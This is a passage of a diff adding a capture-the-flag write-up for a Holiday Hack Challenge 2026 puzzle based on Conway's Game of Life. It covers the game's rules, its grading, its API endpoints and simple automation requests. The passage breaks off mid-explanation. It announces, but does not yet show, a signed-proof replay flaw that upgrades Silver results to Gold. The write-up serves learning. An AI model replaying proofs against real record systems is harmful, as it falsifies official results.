@@ -31,6 +31,8 @@
     
   
   
+    <meta name="description" content="Three JavaScript solvers, two legitimate performances, and a cross-attempt proof replay that turns a Silver performance into Gold in the Official Records.">
+  
   
     <meta name="keywords" content="HHC2026,">
   
@@ -49,12 +51,7 @@
   <meta property="og:url" content="http://localhost:1313/articles/santas-game-of-ice/">
 	<meta property="og:site_name" content="Holiday Hack Challenge 2026">
 	<meta property="og:title" content="Santas Game of Ice">
-	<meta property="og:description" content="Objective # Difficulty Description 3/5 Chimney Scissorsticks, in front of the pyramid, needs the Toyshop door cleared in Santa’s Game of Ice, and has questions about the judges’ records while you’re at it. NPC mission statement # Welcome, welcome, to the rink! Chimney Scissorsticks, head judge, scorecards at the ready!
-Our first event: the ice from that pyramid has crept all the way over and sealed the Toyshop’s front door. Rude choreography.
-First, a warm-up routine. Use Winter Magic and Frost Pulses to relight the Toyshop. Then the main event: clear the entrance.
-And now, a judge’s confession. I’ve seen Silver performances show up as Gold in the Official Records. The scoreboard says one thing and the record book says another!
-Skate the routine, then show the panel exactly how a Silver becomes a Gold. We can’t fix a scoring flaw nobody can demonstrate. Pay very close attention to instructions and each assignment’s objective details. They explain important things like how the pond’s water and ice respond to Winter Magic and Frost Pulses.
-Judges, raise your cards… it’s a perfect ten for enthusiasm!">
+	<meta property="og:description" content="Automating Conway’s Game of Life and exploiting a signed proof replay vulnerability in Santa’s Game of Ice.">
 	<meta property="og:locale" content="en_us">
 	<meta property="og:type" content="article">
 		<meta property="article:section" content="articles">
@@ -65,12 +62,7 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
   
 	<meta name="twitter:card" content="summary">
 	<meta name="twitter:title" content="Santas Game of Ice">
-	<meta name="twitter:description" content="Objective # Difficulty Description 3/5 Chimney Scissorsticks, in front of the pyramid, needs the Toyshop door cleared in Santa’s Game of Ice, and has questions about the judges’ records while you’re at it. NPC mission statement # Welcome, welcome, to the rink! Chimney Scissorsticks, head judge, scorecards at the ready!
-Our first event: the ice from that pyramid has crept all the way over and sealed the Toyshop’s front door. Rude choreography.
-First, a warm-up routine. Use Winter Magic and Frost Pulses to relight the Toyshop. Then the main event: clear the entrance.
-And now, a judge’s confession. I’ve seen Silver performances show up as Gold in the Official Records. The scoreboard says one thing and the record book says another!
-Skate the routine, then show the panel exactly how a Silver becomes a Gold. We can’t fix a scoring flaw nobody can demonstrate. Pay very close attention to instructions and each assignment’s objective details. They explain important things like how the pond’s water and ice respond to Winter Magic and Frost Pulses.
-Judges, raise your cards… it’s a perfect ten for enthusiasm!">
+	<meta name="twitter:description" content="Automating Conway’s Game of Life and exploiting a signed proof replay vulnerability in Santa’s Game of Ice.">
 
   
   
@@ -174,6 +166,16 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
 
   
   
+
+  
+  
+  
+  
+  <script
+    defer
+    type="text/javascript"
+    src="/js/mermaid.bundle.46b132e3a662f3d83161af5fa3dce5785effe58ef1ee04e8c4477519a61bbee200207c15029d5f89a98d1bb106e9bf2a9148f8b2d0d318c2a107f3fa63128ab4.js"
+    integrity="sha512-RrEy46Zi89gxYa9fo9zleF7/5Y7x7gToxEd1GaYbvuIAIHwVAp1fiamNG7EG6b8qkUj4stDTGMKhB/P6YxKKtA=="></script>
 
 
 
@@ -375,7 +377,7 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     "articleSection": "Articles",
     "name": "Santas Game of Ice",
     "headline": "Santas Game of Ice",
-    
+    "description": "Automating Conway’s Game of Life and exploiting a signed proof replay vulnerability in Santa’s Game of Ice.",
     "inLanguage": "en-us",
     "url" : "http://localhost:1313/articles/santas-game-of-ice/",
     "author" : {
@@ -391,7 +393,7 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     "keywords": ["HHC2026"],
     
     "mainEntityOfPage": "http://localhost:1313/articles/santas-game-of-ice/",
-    "wordCount":  325 
+    "wordCount":  3500 
   }]
   </script>
 
@@ -706,7 +708,7 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-11-20T11:04:40&#43;01:00">November 20, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>325 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">2 mins</span>
+      <time datetime="2026-11-20T11:04:40&#43;01:00">November 20, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>3500 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">17 mins</span>
     
 
     
@@ -795,6 +797,11 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
         <li><a href="#investigation">Investigation</a></li>
+        <li><a href="#relight-the-toyshop">Relight the Toyshop</a></li>
+        <li><a href="#clear-the-toyshop-entrance--gold">Clear the Toyshop Entrance – Gold</a></li>
+        <li><a href="#demonstrating-the-silver-to-gold-vulnerability">Demonstrating the Silver-to-Gold vulnerability</a></li>
+        <li><a href="#root-cause-analysis">Root cause analysis</a></li>
+        <li><a href="#automating-the-complete-solution">Automating the complete solution</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
@@ -818,6 +825,11 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
         <li><a href="#investigation">Investigation</a></li>
+        <li><a href="#relight-the-toyshop">Relight the Toyshop</a></li>
+        <li><a href="#clear-the-toyshop-entrance--gold">Clear the Toyshop Entrance – Gold</a></li>
+        <li><a href="#demonstrating-the-silver-to-gold-vulnerability">Demonstrating the Silver-to-Gold vulnerability</a></li>
+        <li><a href="#root-cause-analysis">Root cause analysis</a></li>
+        <li><a href="#automating-the-complete-solution">Automating the complete solution</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
@@ -845,7 +857,7 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     loading="lazy"
     decoding="async"
     fetchpriority="low"
-    alt="NPC name"
+    alt="Chimney Scissorsticks"
     src="/characters/santas-game-of-ice-chimneyscissorsticks.png"
     ></figure>
 </p>
@@ -899,7 +911,12 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     </span>
     
 </h2>
-<p>Describe the initial observations, investigation, commands, evidence, and solution in chronological order.</p>
+<p>Santa&rsquo;s Game of Ice initially appears to be a puzzle involving ice blocks, magical interventions, and a rather enthusiastic skating judge. The player must manipulate an ice field to restore the Toyshop&rsquo;s lights and clear its entrance.</p>
+<p>However, Chimney Scissorsticks also mentions a suspicious discrepancy in the judges&rsquo; records: Silver performances have somehow been recorded as Gold.</p>
+<p>That observation is the key to the challenge.</p>
+<p>The ice puzzles introduce the game&rsquo;s mechanics and grading system. The actual security objective is to demonstrate how an authentic Silver performance can acquire an illegitimate Gold entry in the Official Records.</p>
+<p>I approached the challenge by examining the JavaScript application, reproducing its underlying simulation, and automating the necessary performances. Once I had a legitimate Gold result and a separate Silver result, I investigated how the application submitted grades to the server.</p>
+<p>The resulting vulnerability was a <strong>cross-attempt proof replay</strong>, allowing a valid Gold qualification proof to be reused when registering a different attempt.</p>
 
 <h3 class="relative group">Initial observations
     <div id="initial-observations" class="anchor"></div>
@@ -910,6 +927,51 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     </span>
     
 </h3>
+<p>Opening the challenge presents an interactive ice field and several objectives involving Winter Magic and Frost Pulses.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Santa&rsquo;s Game of Ice interface"
+    src="/images/santas-game-of-ice-1.png"
+    ></figure>
+</p>
+<p>The rules are based on <em>Conway&rsquo;s Game of Life</em>, a cellular automaton in which each cell is either alive or dead. The next generation is calculated from the state of the eight surrounding cells.</p>
+<p>The familiar rules are:</p>
+<ul>
+<li>A dead cell becomes alive if it has exactly three living neighbours.</li>
+<li>A living cell survives if it has two or three living neighbours.</li>
+<li>All other living cells die.</li>
+</ul>
+<p>These rules are commonly described as <strong>B3/S23</strong>, where B3 represents birth with three neighbours and S23 represents survival with two or three neighbours.</p>
+<p>The game uses a finite grid, meaning cells outside the board are treated as dead.</p>
+<p>A Frost Pulse advances the simulation by one generation. Winter Magic allows the player to change the state of a cell before that generation is calculated.</p>
+<p>The player therefore has some control over the evolution of the field, but the number of permitted changes is limited.</p>
+<p>The initial training assignment requires the player to restore four Toyshop lights. The main assignment then requires clearing four ice blocks from the entrance while leaving the entire field in a stable state.</p>
+<p>The grading system introduces another constraint:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Grade</th>
+					<th>Winter Magic Changes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Gold</td>
+					<td>3 or fewer</td>
+			</tr>
+			<tr>
+					<td>Silver</td>
+					<td>4–5</td>
+			</tr>
+	</tbody>
+</table>
+<p>The main assignment permits a maximum of five changes and sixteen Frost Pulses.</p>
+<p>A successful performance is consequently determined by both the final state of the simulation and the number of interventions required to reach it.</p>
+<p>The challenge also distinguishes between <strong>Activity</strong>, which represents the actual performance, and <strong>Official Records</strong>, where the judges store the result.</p>
+<p>That distinction becomes essential later.</p>
 
 <h3 class="relative group">Investigation
     <div id="investigation" class="anchor"></div>
@@ -921,6 +983,735 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     
 </h3>
 
+<h4 class="relative group">Examining the JavaScript application
+    <div id="examining-the-javascript-application" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#examining-the-javascript-application" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I began by examining the resources loaded by the application:</p>
+<p><code>https://santas-ice.2026.holidayhackchallenge.com</code></p>
+<p>The main application logic was contained in:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/static/toyshop.bundle.js</span></span></code></pre></div></div>
+<p>Unlike some of the other Holiday Hack Challenge minigames, this application did not use Phaser or another obvious game engine.</p>
+<p>Instead, it was implemented in vanilla JavaScript.</p>
+<p>The bundle was also obfuscated. Function names and string references had been replaced with generated identifiers, making direct inspection more difficult.</p>
+<p>The opening section contained a string decoder similar to:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">_0x2e3e</span>(<span style="color:#a6e22e">index</span>, <span style="color:#a6e22e">key</span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e">// Resolve an encoded string from the
+</span></span></span><span style="display:flex;"><span>    <span style="color:#75715e">// application&#39;s obfuscated string table.
+</span></span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The original implementation was more complicated, but the purpose was straightforward: hide meaningful strings behind dynamically resolved references.</p>
+<p>For this investigation, I did not need to reconstruct the entire application.</p>
+<p>I concentrated on identifying the rules of the simulation, the state transitions, and the communication between the browser and the backend.</p>
+
+<h4 class="relative group">Understanding the game state
+    <div id="understanding-the-game-state" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#understanding-the-game-state" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Examining the application revealed a REST API that maintained the assignments, attempts, board states, and official results.</p>
+<p>The most relevant endpoints were:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Method</th>
+					<th>Endpoint</th>
+					<th>Purpose</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>GET</td>
+					<td><code>/api/overview</code></td>
+					<td>Retrieve assignments and overall progress</td>
+			</tr>
+			<tr>
+					<td>GET</td>
+					<td><code>/api/attempts/{id}</code></td>
+					<td>Retrieve the board and current attempt</td>
+			</tr>
+			<tr>
+					<td>POST</td>
+					<td><code>/api/attempts/{id}/pulse</code></td>
+					<td>Apply Winter Magic and advance one generation</td>
+			</tr>
+			<tr>
+					<td>POST</td>
+					<td><code>/api/attempts/{id}/restart</code></td>
+					<td>Start a new attempt</td>
+			</tr>
+			<tr>
+					<td>POST</td>
+					<td><code>/api/attempts/{id}/record-training</code></td>
+					<td>Record the training result</td>
+			</tr>
+			<tr>
+					<td>POST</td>
+					<td><code>/api/attempts/{id}/qualify</code></td>
+					<td>Request a signed qualification proof</td>
+			</tr>
+			<tr>
+					<td>POST</td>
+					<td><code>/api/attempts/{id}/official-record</code></td>
+					<td>Submit a proof for an official result</td>
+			</tr>
+	</tbody>
+</table>
+<p>The browser could retrieve an assignment directly:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">overview</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">fetch</span>(<span style="color:#e6db74">&#34;/api/overview&#34;</span>)
+</span></span><span style="display:flex;"><span>).<span style="color:#a6e22e">json</span>();
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">console</span>.<span style="color:#a6e22e">log</span>(<span style="color:#a6e22e">overview</span>.<span style="color:#a6e22e">assignments</span>);</span></span></code></pre></div></div>
+<p>Each assignment exposed its current attempt identifier, allowing the full state to be retrieved:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">assignment</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">overview</span>.<span style="color:#a6e22e">assignments</span>.<span style="color:#a6e22e">find</span>(
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">a</span> =&gt; <span style="color:#a6e22e">a</span>.<span style="color:#a6e22e">assignment_key</span> <span style="color:#f92672">===</span> <span style="color:#e6db74">&#34;clear-the-toyshop-entrance&#34;</span>
+</span></span><span style="display:flex;"><span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">response</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">fetch</span>(
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">`/api/attempts/</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">assignment</span>.<span style="color:#a6e22e">latest_attempt_id</span><span style="color:#e6db74">}</span><span style="color:#e6db74">`</span>
+</span></span><span style="display:flex;"><span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">state</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">response</span>.<span style="color:#a6e22e">json</span>();
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">console</span>.<span style="color:#a6e22e">log</span>(<span style="color:#a6e22e">state</span>);</span></span></code></pre></div></div>
+<p>The response provided the information required to reproduce the simulation locally, including:</p>
+<ul>
+<li>Board dimensions and living-cell coordinates.</li>
+<li>The ruleset, identified as <code>finite-b3-s23-v1</code>.</li>
+<li>Coordinates where Winter Magic was permitted.</li>
+<li>Protected cells and objective constraints.</li>
+<li>Maximum generation count and edit budget.</li>
+<li>Current generation, revision, and qualification status.</li>
+</ul>
+<p>The grid measured <strong>16 × 13 cells</strong>, with coordinates represented as <code>[x, y]</code> pairs.</p>
+<p>An especially useful field was <code>board_fingerprint</code>, which allowed an automated script to verify that it was operating on the expected initial board.</p>
+<p>This mattered because the solutions were derived for specific starting configurations. Applying the same sequence to a different board could produce entirely different results.</p>
+
+<h4 class="relative group">Automating Frost Pulses
+    <div id="automating-frost-pulses" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#automating-frost-pulses" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The application sends Winter Magic changes and Frost Pulses through the same endpoint.</p>
+<p>A typical request resembles:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">POST /api/attempts/{id}/pulse
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">Content-Type: application/json
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">X-CSRF-Token: &lt;session token&gt;</span></span></span></code></pre></div></div>
+<p>With a JSON body:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;revision&#34;</span>: <span style="color:#ae81ff">0</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;edit&#34;</span>: {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;x&#34;</span>: <span style="color:#ae81ff">5</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;y&#34;</span>: <span style="color:#ae81ff">8</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;alive&#34;</span>: <span style="color:#66d9ef">true</span>
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The <code>edit</code> object describes the cell to modify before advancing the simulation.</p>
+<p>If no edit is required, the request contains only the current revision:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;revision&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The revision is important. Each successful operation advances the attempt&rsquo;s state, so the next request must use the revision returned by the server.</p>
+<p>Rather than hardcoding revision numbers, the automated scripts retrieve the updated attempt after every Frost Pulse.</p>
+<p>The basic implementation is:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> (<span style="color:#66d9ef">const</span> <span style="color:#a6e22e">move</span> <span style="color:#66d9ef">of</span> <span style="color:#a6e22e">moves</span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(<span style="color:#e6db74">`</span><span style="color:#e6db74">${</span><span style="color:#a6e22e">base</span><span style="color:#e6db74">}</span><span style="color:#e6db74">/pulse`</span>, {
+</span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">revision</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">state</span>.<span style="color:#a6e22e">attempt</span>.<span style="color:#a6e22e">revision</span>,
+</span></span><span style="display:flex;"><span>        ...(<span style="color:#a6e22e">move</span> <span style="color:#f92672">?</span> { <span style="color:#a6e22e">edit</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">move</span> } <span style="color:#f92672">:</span> {})
+</span></span><span style="display:flex;"><span>    });
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">state</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">api</span>(<span style="color:#a6e22e">base</span>);
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>This allowed the full puzzle to be executed programmatically without interacting with the ice field using the mouse.</p>
+<p>The next task was finding the correct sequence of changes.</p>
+
+<h4 class="relative group">Solving the cellular automaton
+    <div id="solving-the-cellular-automaton" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#solving-the-cellular-automaton" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Because the ruleset and initial board were available, I could reproduce the evolution of the ice field outside the browser.</p>
+<p>For each generation, the state of a cell is determined by:</p>
+<span class="katex-display"><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML" display="block"><semantics><mrow><msub><mi>s</mi><mrow><mi>t</mi><mo>+</mo><mn>1</mn></mrow></msub><mo stretchy="false">(</mo><mi>x</mi><mo separator="true">,</mo><mi>y</mi><mo stretchy="false">)</mo><mo>=</mo><mrow><mo fence="true">{</mo><mtable rowspacing="0.36em" columnalign="left left" columnspacing="1em"><mtr><mtd><mstyle scriptlevel="0" displaystyle="false"><mn>1</mn></mstyle></mtd><mtd><mstyle scriptlevel="0" displaystyle="false"><mrow><mtext>if </mtext><mi>n</mi><mo>=</mo><mn>3</mn></mrow></mstyle></mtd></mtr><mtr><mtd><mstyle scriptlevel="0" displaystyle="false"><mn>1</mn></mstyle></mtd><mtd><mstyle scriptlevel="0" displaystyle="false"><mrow><mtext>if </mtext><msub><mi>s</mi><mi>t</mi></msub><mo stretchy="false">(</mo><mi>x</mi><mo separator="true">,</mo><mi>y</mi><mo stretchy="false">)</mo><mo>=</mo><mn>1</mn><mo>∧</mo><mi>n</mi><mo>=</mo><mn>2</mn></mrow></mstyle></mtd></mtr><mtr><mtd><mstyle scriptlevel="0" displaystyle="false"><mn>0</mn></mstyle></mtd><mtd><mstyle scriptlevel="0" displaystyle="false"><mtext>otherwise</mtext></mstyle></mtd></mtr></mtable></mrow></mrow><annotation encoding="application/x-tex">
+s_{t+1}(x,y)=
+\begin{cases}
+1 &amp; \text{if } n=3 \\
+1 &amp; \text{if } s_t(x,y)=1 \land n=2 \\
+0 &amp; \text{otherwise}
+\end{cases}
+</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="katex-base"><span class="katex-strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mord"><span class="mord mathnormal">s</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.3011em;"><span style="top:-2.55em;margin-left:0em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mtight"><span class="mord mathnormal mtight">t</span><span class="mbin mtight">+</span><span class="mord mtight">1</span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.2083em;"><span></span></span></span></span></span></span><span class="mopen">(</span><span class="mord mathnormal">x</span><span class="mpunct">,</span><span class="mspace" style="margin-right:0.1667em;"></span><span class="mord mathnormal" style="margin-right:0.0359em;">y</span><span class="mclose">)</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="katex-base"><span class="katex-strut" style="height:4.32em;vertical-align:-1.91em;"></span><span class="minner"><span class="mopen"><span class="delimsizing mult"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:2.35em;"><span style="top:-2.2em;"><span class="pstrut" style="height:3.15em;"></span><span class="delimsizinginner delim-size4"><span>⎩</span></span></span><span style="top:-2.192em;"><span class="pstrut" style="height:3.15em;"></span><span style="height:0.316em;width:0.8889em;"><svg xmlns="http://www.w3.org/2000/svg" width="0.8889em" height="0.316em" style="width:0.8889em" viewBox="0 0 888.89 316" preserveAspectRatio="xMinYMin"><path d="M384 0 H504 V316 H384z M384 0 H504 V316 H384z"/></svg></span></span><span style="top:-3.15em;"><span class="pstrut" style="height:3.15em;"></span><span class="delimsizinginner delim-size4"><span>⎨</span></span></span><span style="top:-4.292em;"><span class="pstrut" style="height:3.15em;"></span><span style="height:0.316em;width:0.8889em;"><svg xmlns="http://www.w3.org/2000/svg" width="0.8889em" height="0.316em" style="width:0.8889em" viewBox="0 0 888.89 316" preserveAspectRatio="xMinYMin"><path d="M384 0 H504 V316 H384z M384 0 H504 V316 H384z"/></svg></span></span><span style="top:-4.6em;"><span class="pstrut" style="height:3.15em;"></span><span class="delimsizinginner delim-size4"><span>⎧</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:1.85em;"><span></span></span></span></span></span></span><span class="mord"><span class="mtable"><span class="col-align-l"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:2.41em;"><span style="top:-4.41em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord">1</span></span></span><span style="top:-2.97em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord">1</span></span></span><span style="top:-1.53em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord">0</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:1.91em;"><span></span></span></span></span></span><span class="arraycolsep" style="width:1em;"></span><span class="col-align-l"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:2.41em;"><span style="top:-4.41em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord text"><span class="mord">if </span></span><span class="mord mathnormal">n</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mord">3</span></span></span><span style="top:-2.97em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord text"><span class="mord">if </span></span><span class="mord"><span class="mord mathnormal">s</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.2806em;"><span style="top:-2.55em;margin-left:0em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mathnormal mtight">t</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.15em;"><span></span></span></span></span></span></span><span class="mopen">(</span><span class="mord mathnormal">x</span><span class="mpunct">,</span><span class="mspace" style="margin-right:0.1667em;"></span><span class="mord mathnormal" style="margin-right:0.0359em;">y</span><span class="mclose">)</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mord">1</span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin">∧</span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mord mathnormal">n</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">=</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mord">2</span></span></span><span style="top:-1.53em;"><span class="pstrut" style="height:3.008em;"></span><span class="mord"><span class="mord text"><span class="mord">otherwise</span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:1.91em;"><span></span></span></span></span></span></span></span><span class="mclose nulldelimiter"></span></span></span></span></span></span>
+<p>Here, <span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><msub><mi>s</mi><mi>t</mi></msub><mo stretchy="false">(</mo><mi>x</mi><mo separator="true">,</mo><mi>y</mi><mo stretchy="false">)</mo></mrow><annotation encoding="application/x-tex">s_t(x,y)</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="katex-base"><span class="katex-strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mord"><span class="mord mathnormal">s</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.2806em;"><span style="top:-2.55em;margin-left:0em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="katex-sizing reset-size6 size3 mtight"><span class="mord mathnormal mtight">t</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.15em;"><span></span></span></span></span></span></span><span class="mopen">(</span><span class="mord mathnormal">x</span><span class="mpunct">,</span><span class="mspace" style="margin-right:0.1667em;"></span><span class="mord mathnormal" style="margin-right:0.0359em;">y</span><span class="mclose">)</span></span></span></span>
+ is the current cell state and <span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>n</mi></mrow><annotation encoding="application/x-tex">n</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="katex-base"><span class="katex-strut" style="height:0.4306em;"></span><span class="mord mathnormal">n</span></span></span></span>
+ is the number of living neighbours.</p>
+<p>A stable field satisfies:</p>
